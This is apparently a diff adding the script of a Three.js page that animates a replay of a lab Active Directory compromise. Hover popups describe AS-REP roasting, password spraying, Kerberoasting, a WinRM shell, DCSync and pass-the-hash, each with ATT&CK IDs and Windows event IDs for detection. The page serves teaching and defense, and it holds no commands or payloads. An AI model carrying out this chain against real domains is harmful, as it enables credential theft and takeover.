+        "float h(vec2 p){ return fract(sin(dot(p, vec2(12.9898, 78.233))) * 43758.5453); }",
+        "vec3 toSRGB(vec3 c){ c = max(c, 0.); return mix(c * 12.92, 1.055 * pow(c, vec3(1. / 2.4)) - .055, step(.0031308, c)); }",
+        "void main(){",
+        "  vec2 d = vUv - .5; float r2 = dot(d, d); vec2 o = d * r2 * ca * .02;",
+        "  vec3 c = vec3(texture2D(tDiffuse, vUv - o).r, texture2D(tDiffuse, vUv).g, texture2D(tDiffuse, vUv + o).b);",
+        "  c = toSRGB(c);",
+        "  float l = dot(c, vec3(.2126, .7152, .0722));",
+        "  c = mix(c, c * vec3(.95, 1., 1.05), (1. - l) * .4);",
+        "  c = mix(c, c * vec3(1.08, .98, .9), smoothstep(.55, 1., l) * .5);",
+        "  c = mix(c, c * vec3(1.12, .92, .92), red * (1. - l) * .5);",
+        "  c = (c - .5) * 1.06 + .5;",
+        "  c *= 1. - vig * smoothstep(.12, .62, r2 * 1.6);",
+        "  c += (h(vUv * res + fract(time) * 91.7) - .5) * grain;",
+        "  gl_FragColor = vec4(c, 1.);",
+        "}"].join("\n")
+    };
+    if (THREE.EffectComposer && THREE.ShaderPass) {
+      try {
+        let rt;
+        if (renderer.capabilities.isWebGL2) { try { rt = new THREE.WebGLRenderTarget(800, 600, {minFilter: THREE.LinearFilter, magFilter: THREE.LinearFilter, format: THREE.RGBAFormat, type: THREE.HalfFloatType}); } catch (e) { rt = undefined; } }
+        composer = new THREE.EffectComposer(renderer, rt);
+        if (THREE.SSAOPass && THREE.SimplexNoise) {
+          try {
+            ssao = new THREE.SSAOPass(scene, camera, 800, 600);
+            ssao.kernelRadius = .5; ssao.minDistance = .0008; ssao.maxDistance = .04;
+            ssao.overrideVisibility = function () { const cache = this._visibilityCache; this.scene.traverse(o => cache.set(o, o.visible)); fx().forEach(o => { o.visible = false; }); };
+            composer.addPass(ssao);
+          } catch (e) { ssao = null; }
+        }
+        if (!ssao) composer.addPass(new THREE.RenderPass(scene, camera));
+        if (THREE.BokehPass) {
+          try {
+            bokeh = new THREE.BokehPass(scene, camera, {focus: 15, aperture: .00045, maxblur: .006, width: 800, height: 600});
+            const br = bokeh.render.bind(bokeh); bokeh.render = (...a) => { const back = hideFx(); br(...a); back(); };
+            composer.addPass(bokeh);
+          } catch (e) { bokeh = null; }
+        }
+        if (THREE.UnrealBloomPass) { bloom = new THREE.UnrealBloomPass(new THREE.Vector2(800, 600), .6, .6, .72); composer.addPass(bloom); }
+        grade = new THREE.ShaderPass(GradeShader); composer.addPass(grade);
+        if (THREE.FXAAShader) { fxaa = new THREE.ShaderPass(THREE.FXAAShader); composer.addPass(fxaa); }
+      } catch (e) { composer = bloom = ssao = bokeh = grade = fxaa = null; }
+    }
+    if (!composer) renderer.outputEncoding = THREE.sRGBEncoding;
+
+    const fall = {kali: 1.0, mturner: 2.4, jsmith: 3.4, bwilson: 3.45, svc_web: 4.45, dc01: 5.45, svc_sql: 6.45};
+    const moves = [
+      {from:"kali", to:"mturner", a:2.0, b:2.4, col:0xff5a4a},
+      {from:"kali", to:"jsmith", a:3.0, b:3.4, col:0xff5a4a},
+      {from:"kali", to:"bwilson", a:3.05, b:3.45, col:0xff5a4a},
+      {from:"jsmith", to:"svc_web", a:4.05, b:4.45, col:0xff5a4a},
+      {from:"svc_web", to:"dc01", a:5.05, b:5.45, col:0xff5a4a},
+      {from:"dc01", to:"svc_sql", a:6.05, b:6.45, col:0xff5a4a},
+      {from:"dc01", to:"mturner", a:6.0, b:6.4, col:0xff5a4a},
+      {from:"kali", to:"dc01", a:7.0, b:7.5, col:0xffcf3d}
+    ];
+    moves.forEach(m => { Object.assign(m, mkPkt(m.col)); m.hist = []; });
+    const cams = [
+      [[17, 15, 21], [0, 0, 0]],
+      [[-18, 7, 16], [-7, .8, 4]],
+      [[-10, 4.6, 11], [-4.5, 1.3, 3.6]],
+      [[-2.5, 7.5, 14], [0, 1, 4.2]],
+      [[3.5, 5.5, 8], [-2, 1.6, -.6]],
+      [[6.5, 4.2, -.5], [.5, 2, -5.2]],
+      [[0, 21, 5], [0, 0, -.5]],
+      [[-5.5, 3.6, -10.5], [.5, 2.6, -5.4]],
+      [[18, 18, 19], [0, 0, 0]]
+    ];
+    const sm = t => t * t * (3 - 2 * t);
+    const camPos = new THREE.Vector3(), camLook = new THREE.Vector3(), tA = new THREE.Vector3(), tB = new THREE.Vector3(), look = new THREE.Vector3(), v = new THREE.Vector3(), UP = new THREE.Vector3(0, 1, 0), col = new THREE.Color(), tmpC = new THREE.Color();
+    const LED = {red: L(0xff3d2e).multiplyScalar(1.8), redOff: L(0x2a0a08), grn: L(0x3dff9a).multiplyScalar(1.6), grnOff: L(0x0a2a18), cyn: L(0x6fd3ff).multiplyScalar(1.6), cynOff: L(0x0a1a26), gld: L(0xffcf3d).multiplyScalar(1.8), gldOff: L(0x2a2000)};
+    let mx = 0, my = 0, W = 1, H = 1, off = 0;
+    app.addEventListener("pointermove", e => { const r = app.getBoundingClientRect(); mx = (e.clientX - r.left) / r.width - .5; my = (e.clientY - r.top) / r.height - .5; });
+    const fit = () => {
+      W = cv.clientWidth || 1; H = cv.clientHeight || 1;
+      renderer.setPixelRatio(DPR); renderer.setSize(W, H, false); camera.aspect = W / H; camera.fov = W < 760 ? 58 : 40; camera.updateProjectionMatrix();
+      if (composer) {
+        composer.setPixelRatio && composer.setPixelRatio(DPR); composer.setSize(W, H);
+        if (fxaa) fxaa.material.uniforms.resolution.value.set(1 / (W * DPR), 1 / (H * DPR));
+        grade.uniforms.res.value.set(W * DPR, H * DPR);
+      }
+      if (mirror && mirror.getRenderTarget) mirror.getRenderTarget().setSize(Math.round(W * DPR * .6), Math.round(H * DPR * .6));
+    };
+    const stageRO = new ResizeObserver(fit); stageRO.observe(cv); fit();
+    const boot0 = performance.now();
+
+    /* recap: point at a machine to see what it did in the attack */
+    const ROLE = {
+      kali: {k: "attacker · 192.168.56.20", used: [["every step", ""]], p: "A Linux box that started with no credentials. Every scan, roast, spray and login in this replay came from here.", d: "One source address behind every alert in the chain."},
+      mturner: {k: "workstation · user account", used: [["AS-REP roast", "T1558.004"], ["DCSync", "T1003.006"]], p: "Pre-authentication was turned off, so its hash came out without a password and cracked offline. Its group also held replication rights, which later pulled every hash from the DC.", d: "4768 with pre-auth type 0, then 4662 replication from a non DC."},
+      jsmith: {k: "workstation · user account", used: [["password spray", "T1110.003"], ["Kerberoast", "T1558.003"]], p: "Fell to a single seasonal password in the spray. Logged in as jsmith, the attacker requested service tickets and cracked svc_web's.", d: "4771 failures across many accounts, then 4769 RC4 tickets."},
+      bwilson: {k: "workstation · user account", used: [["password spray", "T1110.003"]], p: "Used the same seasonal password as jsmith. A valid login, but nothing more was needed from it.", d: "One 4771 failure per account from a single source."},
+      svc_web: {k: "server · service account with an SPN", used: [["Kerberoast", "T1558.003"], ["WinRM shell", "T1021.006"]], p: "A weak password behind an SPN cracked offline. The account was in Remote Management Users, so it opened a PowerShell session on the DC.", d: "4624 network logon on the DC, then wsmprovhost.exe spawning PowerShell."},
+      svc_sql: {k: "server · service account with an SPN", used: [["Kerberoast", "T1558.003"], ["DCSync", "T1003.006"]], p: "Its service ticket was requested in the Kerberoast along with svc_web's, and its hash left the domain with every other account in the DCSync. The shell on the DC came through svc_web.", d: "A 4769 RC4 ticket request for its SPN, then the 4662 event on the DC."},
+      dc01: {k: "domain controller · 192.168.56.10", used: [["recon", "T1046"], ["WinRM shell", "T1021.006"], ["DCSync", "T1003.006"], ["pass-the-hash", "T1550.002"]], p: "Port 88 gave it away in recon. It handed every hash to DCSync, and the Administrator hash logged straight back in as Domain Admin.", d: "4662 from a non DC, then a 4624 type 3 NTLM logon as Administrator."}
+    };
+    const pop = $("hostpop"), ray = new THREE.Raycaster(), ptr = new THREE.Vector2();
+    const hosts = Object.entries(N).map(([id, n]) => {
+      const bb = new THREE.Box3().setFromObject(n.obj), sz = bb.getSize(new THREE.Vector3()), c = bb.getCenter(new THREE.Vector3());
+      const m = new THREE.Mesh(new THREE.BoxGeometry(sz.x + .4, sz.y + .4, sz.z + .4), new THREE.MeshBasicMaterial({visible: false}));
+      m.position.copy(c); m.userData.id = id; m.updateMatrixWorld(true); return m;
+    });
+    let rs = 1;
+    let hov = null, shownPop = null, ptrIn = false, ptrX = 0, ptrY = 0, touchPick = false;
+    const esc = t => String(t).replace(/[&<>"]/g, c => ({"&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;"}[c]));
+    const fillPop = id => {
+      const r = ROLE[id], nm = id === "dc01" ? "DC01" : id;
+      pop.innerHTML = `<div class="k"><b>${esc(r.k.split(" · ")[0])}</b> · ${esc(r.k.split(" · ").slice(1).join(" · ") || "lab.local")}</div><h3>${esc(nm)}</h3><div class="used">${r.used.map(([a, b]) => `<span>${esc(a)}${b ? `<em>${esc(b)}</em>` : ""}</span>`).join("")}</div><p>${esc(r.p)}</p><div class="det"><i>blue team</i>${esc(r.d)}</div>`;
+    };
+    const pickAt = (x, y) => {
+      const r = cv.getBoundingClientRect();
+      for (const [id, n] of Object.entries(N)) {
+        if (n.el.style.display === "none") continue;
+        const b = n.el.getBoundingClientRect();
+        if (b.width && x >= b.left - 4 && x <= b.right + 4 && y >= b.top - 4 && y <= b.bottom + 4) return id;
+      }
+      ptr.set((x - r.left) / r.width * 2 - 1, -((y - r.top) / r.height) * 2 + 1);
+      ray.setFromCamera(ptr, camera);
+      const hit = ray.intersectObjects(hosts, false)[0];
+      return hit ? hit.object.userData.id : null;
+    };
+    app.addEventListener("pointermove", e => { if (e.pointerType !== "mouse") return; ptrIn = true; ptrX = e.clientX; ptrY = e.clientY; });
+    app.addEventListener("pointerleave", () => { ptrIn = false; });
+    app.addEventListener("pointerdown", e => {
+      if (e.pointerType === "mouse" || e.target.closest(".card,.pop,button,a")) return;
+      ptrIn = true; touchPick = true; ptrX = e.clientX; ptrY = e.clientY;
+    });
+
+    /* keep it smooth: step quality down on slower machines */
+    let level = 0, acc = 0, cnt = 0, warm = 0;
+    const degrade = () => {
+      level++;
+      if (level === 1) { DPR = Math.min(DPR, 1); fit(); }
+      else if (level === 2) { if (bokeh) bokeh.enabled = false; if (ssao) { ssao.enabled = false; composer.insertPass(new THREE.RenderPass(scene, camera), 0); } }
+      else if (level === 3) { if (mirror) { mirror.visible = false; floorMat.transparent = false; floorMat.opacity = 1; floorMat.needsUpdate = true; } key.shadow.mapSize.set(1024, 1024); if (key.shadow.map) { key.shadow.map.dispose(); key.shadow.map = null; } }
+    };
+
+    return (now, dt) => {
+      frame++;
+      if (level < 3 && !calm) { warm++; if (warm > 30) { acc += dt; cnt++; if (cnt >= 40) { if (acc / cnt > 1 / 38) { degrade(); warm = 0; } acc = cnt = 0; } } }
+      const n = cams.length - 1;
+      const i = Math.min(n - 1, Math.floor(p)), k = sm(Math.min(1, p - i));
+      camPos.copy(tA.set(...cams[i][0])).lerp(tB.set(...cams[i + 1][0]), k);
+      camLook.copy(tA.set(...cams[i][1])).lerp(tB.set(...cams[i + 1][1]), k);
+      rs += ((cur === LAST && Math.abs(p - LAST) < .3 ? 0 : 1) - rs) * .04;
+      if (!calm) camPos.applyAxisAngle(UP, (Math.sin(now / 6000) * .16 + mx * .1) * rs);
+      camPos.y -= my * rs;
+      if (!calm) camPos.y += Math.sin(now / 2200) * .18 * rs;
+      camera.position.copy(camPos); look.lerp(camLook, calm ? 1 : .12); camera.lookAt(look);
+      off += ((W > 900 && p > .5 ? (p < LAST - .5 ? -W * .14 : -W * .08) : 0) - off) * (calm ? 1 : .05);
+      if (Math.abs(off) > .5) camera.setViewOffset(W, H, off, 0, W, H); else if (camera.view && camera.view.enabled) camera.clearViewOffset();
+      overhead.visible = camera.position.y < 9.4;
+      const hiCam = Math.max(0, Math.min(1, (camera.position.y - 8) / 6));
+      shaftMat.opacity = .05 * (1 - hiCam);
+
+      const recapOn = cur === LAST && Math.abs(p - LAST) < .05;
+      if (recapOn && ptrIn) {
+        const over = document.elementFromPoint(ptrX, ptrY);
+        const blocked = over && over.closest && over.closest(".card,.pop,.ctrl,.top,button,a");
+        const id = blocked ? null : pickAt(ptrX, ptrY);
+        if (!touchPick || id || !blocked) hov = id;
+        touchPick = false;
+      } else if (!recapOn) hov = null;
+      if (hov !== shownPop) { if (hov) { fillPop(hov); pop.classList.add("on"); } else pop.classList.remove("on"); shownPop = hov; }
+      cv.style.cursor = hov ? "pointer" : "";
+      const da = Math.max(0, Math.min(1, (p - 7.3) / .5));
+      for (const [id, nd] of Object.entries(N)) {
+        let want = C.dim;
+        if (id === "dc01" && p >= 1.4 && p < fall.dc01) want = C.gold;
+        const owned = id !== "kali" && (p >= fall[id] || p >= 6.4);
+        if (owned) want = C.red;
+        if (id === "kali") want = C.red;
+        if (id === "dc01" && da > 0) want = C.gold;
+        nd.col.lerp(want, .1);
+        const boot = calm ? 1 : Math.min(1, Math.max(0, (now - boot0 - (nd.x + 12) * 90) / 600));
+        const ud = nd.obj.userData;
+        const hk = hov === id ? 2.2 : hov ? .55 : 1;
+        ud.accents.forEach(m => m.color.copy(nd.col).multiplyScalar(hk * boot * (owned ? 2.2 + Math.sin(now / 150 + nd.x) * .6 : 1.4)));
+        const state = id === "kali" ? "atk" : id === "dc01" && da > .5 ? "da" : owned ? "owned" : id === "dc01" && p >= 1.4 ? "gold" : "idle";
+        nd.scrollT -= dt;
+        const scroll = (state === "owned" || state === "atk") && nd.scrollT <= 0 && !calm;
+        if (scroll) nd.scrollT = state === "atk" ? .22 : .12;
+        ud.screen.draw(state, scroll);
+        if (ud.slight) { ud.slight.color.lerp(state === "owned" ? C.red : C.scr, .08); ud.slight.intensity = (state === "owned" ? 1.4 + Math.sin(now / 90) * .2 : .9) * boot; }
+        if (ud.leds) {
+          const mesh = ud.leds;
+          for (let j = 0; j < 7; j++) {
+            const idx = Math.random() * ud.ledN | 0, on = Math.random() > .25;
+            if (id === "dc01" && da > .5) col.copy(on ? LED.gld : LED.gldOff);
+            else if (owned) col.copy(on ? LED.red : LED.redOff);
+            else col.copy(idx % 5 === 0 ? (on ? LED.grn : LED.grnOff) : (on ? LED.cyn : LED.cynOff));
+            mesh.setColorAt(idx, col);
+          }
+          if (owned && Math.random() < .2) for (let j = 0; j < ud.ledN; j += 7) mesh.setColorAt(j, col.copy(da > .5 && id === "dc01" ? LED.gld : LED.red));
+          if (mesh.instanceColor) mesh.instanceColor.needsUpdate = true;
+        }
+        v.copy(nd.pos).project(camera);
+        const vis = p > .6 && v.z < 1 && Math.abs(v.x) < 1.1 && Math.abs(v.y) < 1.1;
+        nd.el.style.display = vis ? "" : "none";
+        if (vis) nd.el.style.transform = `translate(${(v.x * .5 + .5) * W}px,${(-v.y * .5 + .5) * H}px) translate(-50%,-150%)`;
+        const cls = "lab" + (id === "dc01" && da > .5 ? " da" : owned ? " pw" : id === "dc01" && p >= 1.4 ? " dc" : "") + (hov === id ? " hov" : "");
+        if (nd.el.className !== cls) { nd.el.className = cls; if (id === "dc01") nd.el.textContent = da > .5 ? "DC01 · Domain Admin" : nd.label; }
+      }
+      ringMat.color.copy(N.dc01.col).multiplyScalar(1.8); dcRing.rotation.z += dt * (.5 + da * 3); dcRing.scale.setScalar(1 + da * .35);
+      edges.forEach(e => {
+        const m = moves.find(m => ((m.from === e.a && m.to === e.b) || (m.from === e.b && m.to === e.a)) && p >= m.a);
+        const hot = m && p >= m.b;
+        tmpC.copy(hot ? (e.a === "kali" && e.b === "dc01" ? C.gold : C.red) : m ? C.cyan : C.base);
+        if (hot || m) tmpC.multiplyScalar(1.7);
+        e.mat.color.lerp(tmpC, .1);
+        if (e.ghost) e.mat.opacity += ((m ? 1 : 0) - e.mat.opacity) * .1;
+        if (!calm) e.tex.offset.x -= dt * (hot ? .9 : .25);
+      });
+      let li = 0;
+      pktLights.forEach(l => { l.intensity = 0; });
+      moves.forEach(m => {
+        const t = (p - m.a) / (m.b - m.a), A = N[m.from], B = N[m.to];
+        if (t > 0 && t < 1) {
+          m.m.visible = true; m.m.position.set(A.x + (B.x - A.x) * t, .5 + Math.sin(t * Math.PI) * 1.8, A.z + (B.z - A.z) * t);
+          if (li < pktLights.length) { const l = pktLights[li++]; l.position.copy(m.m.position); l.color.copy(m.lc); l.intensity = 3.5; }
+          m.hist.unshift(m.m.position.clone()); if (m.hist.length > TRAIL) m.hist.pop();
+          const arr = m.trail.geometry.attributes.position.array; for (let j = 0; j < TRAIL; j++) { const q = m.hist[Math.min(j, m.hist.length - 1)]; arr[j * 3] = q.x; arr[j * 3 + 1] = q.y; arr[j * 3 + 2] = q.z; }
+          m.trail.geometry.attributes.position.needsUpdate = true; m.trail.visible = true;
+        } else { m.m.visible = false; m.trail.visible = false; m.hist.length = 0; }
+        const it = (p - m.b) / .35;
+        if (it > 0 && it < 1) { m.ring.position.set(B.x, .06, B.z); m.ring.material.opacity = .9 * (1 - it); m.ring.scale.setScalar(.4 + it * 2.6); } else m.ring.material.opacity = 0;
+      });
+      const st = (p - 1) / .8;
+      if (st > 0 && st < 1) { scan.material.opacity = .85 * (1 - st); const r = 1 + st * 18; scan.scale.set(r, r, 1); } else scan.material.opacity = 0;
+      beam.material.opacity = da * (.13 + Math.sin(now / 300) * .03);
+      redLight.intensity = p > 5.4 ? Math.min(5, (p - 5.4) * 4.5) : 0;
+      redLight.color.lerp(da > 0 ? C.gold : C.red, .05);
+      const rk = redLight.intensity / 5;
+      scene.fog.color.setRGB(FOG.r + rk * (da > 0 ? .01 : .014), FOG.g + rk * (da > 0 ? .007 : .001), FOG.b);
+      scene.background.copy(scene.fog.color);
+      spots.forEach((s, j) => { if (j < 3) s.color.lerp(rk > .2 ? (da > 0 ? C.gold : L(0xffb0a8)) : L(0xdfe6ff), .03); });
+      if (!calm) { dust.rotation.y += dt * .01; dust.position.y = Math.sin(now / 5000) * .3; }
+      dustMat.color.lerp(p > 5.6 ? (da > 0 ? C.gold : C.red) : C.dust, .05);
+      if (bloom) bloom.strength = .55 + Math.min(1, Math.max(0, p - 5.4)) * .35 + da * .3;
+      if (bokeh && bokeh.enabled) { bokeh.uniforms.focus.value = camera.position.distanceTo(look); bokeh.uniforms.aperture.value = (calm ? 0 : .00045) * (1 - hiCam * .6); }
+      if (grade) { grade.uniforms.time.value = now / 1000; grade.uniforms.red.value += ((rk > .2 && da === 0 ? 1 : 0) - grade.uniforms.red.value) * .03; grade.uniforms.grain.value = calm ? 0 : .035; }
+      if (composer) composer.render(); else renderer.render(scene, camera);
+    };
+  }
+})();
+</script>
+</body>
+</html>
